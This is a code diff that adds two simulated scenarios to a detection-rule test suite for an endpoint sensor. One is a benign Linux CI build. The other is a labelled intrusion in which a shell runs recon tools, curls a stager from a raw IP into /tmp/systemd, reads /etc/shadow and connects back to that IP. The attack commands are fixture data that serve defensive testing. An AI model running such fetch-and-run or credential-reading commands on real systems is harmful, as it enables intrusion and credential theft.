@@ -415,6 +415,32 @@ def benign_workloads(seed: int = 7, base_ts: float = 1_700_000_000.0) -> list:
     out.append(Scenario("benign.stuck_mail_client", LABEL_BENIGN, evs,
                         notes="One account failing repeatedly — brute force's twin."))
 
+    # --- Linux CI build: the near miss for the whole Unix vocabulary --------
+    # This is what a build machine does constantly: a shell running a handful of
+    # recon-shaped commands, compilers executing out of /tmp, and curl fetching
+    # from package hosts. If the Unix rules cannot tell this from an intrusion
+    # they are unusable on the platform the eBPF sensor actually runs on.
+    t = base_ts + 70_000
+    evs = [_proc(1100, "sh", "/bin/sh", ppid=1, parent="systemd",
+                 cmd="/bin/sh -c ./ci/build.sh", ts=t)]
+    for i, tool in enumerate(["uname", "id", "hostname"]):
+        evs.append(_proc(1110 + i, tool, f"/usr/bin/{tool}", ppid=1100,
+                         parent="sh", ts=t + i * 2))
+    for i in range(6):
+        evs.append(_proc(1200 + i, "cc1", "/tmp/ccache/cc1", ppid=1100,
+                         parent="sh", ts=t + 20 + i * 5))
+        for j in range(10):
+            evs.append(_ev(EV_FILE_WRITE, t + 20 + i * 5 + j * 0.1, 1200 + i,
+                           "cc1", {"path": f"/build/out{i}_{j}.o"},
+                           start_ts=t + 20 + i * 5))
+    for i in range(8):
+        evs.append(_proc(1300 + i, "curl", "/usr/bin/curl", ppid=1100, parent="sh",
+                         cmd=f"curl -sSL https://registry.example.com/pkg{i}.tgz",
+                         ts=t + 80 + i * 3))
+    out.append(Scenario("benign.linux_ci_build", LABEL_BENIGN, evs,
+                        notes="Shell recon commands, compilers from /tmp, and curl "
+                              "fetching packages — all three Unix near misses at once."))
+
     return out
 
 
@@ -517,6 +543,34 @@ def attack_scenarios(base_ts: float = 1_700_000_000.0) -> list:
                         technique="T1036.005 → T1547.001 → T1071",
                         expect_rules=("nyx.evasion.masquerade_system_name",
                                       "nyx.persist.run_key")))
+
+    # --- Linux intrusion: recon, stager from /tmp, bare-IP fetch, cred read --
+    # Deliberately shaped like the benign CI scenario above (a shell running
+    # ordinary utilities) and separated from it only by behaviour: more distinct
+    # recon tools, a system binary name in the wrong place, a fetch from a raw
+    # IP, and a read of credential material.
+    t = base_ts + 150_000
+    evs = [_proc(2100, "sh", "/bin/sh", ppid=1, parent="sshd",
+                 cmd="/bin/sh -i", ts=t)]
+    for i, tool in enumerate(["whoami", "id", "hostname", "uname", "w", "getent"]):
+        evs.append(_proc(2110 + i, tool, f"/usr/bin/{tool}", ppid=2100,
+                         parent="sh", ts=t + 2 + i * 3))
+    evs += [
+        _proc(2200, "curl", "/usr/bin/curl", ppid=2100, parent="sh",
+              cmd="curl -s http://198.51.100.23/s -o /tmp/systemd", ts=t + 30),
+        _proc(2201, "systemd", "/tmp/systemd", ppid=2100, parent="sh",
+              ts=t + 35, signed=False),
+        _ev(EV_FILE_READ, t + 40, 2201, "systemd", {"path": "/etc/shadow"},
+            start_ts=t + 35),
+        _ev(EV_NET_CONNECT, t + 50, 2201, "systemd",
+            {"ip": "198.51.100.23", "port": 8443}, start_ts=t + 35),
+    ]
+    out.append(Scenario("attack.linux_recon_stager", LABEL_MALICIOUS, evs,
+                        technique="T1082 → T1105 → T1036.005 → T1003",
+                        expect_rules=("nyx.discovery.tool_burst",
+                                      "nyx.c2.lolbin_download",
+                                      "nyx.evasion.system_name_wrong_path",
+                                      "nyx.cred.store_read")))
 
     return out
 
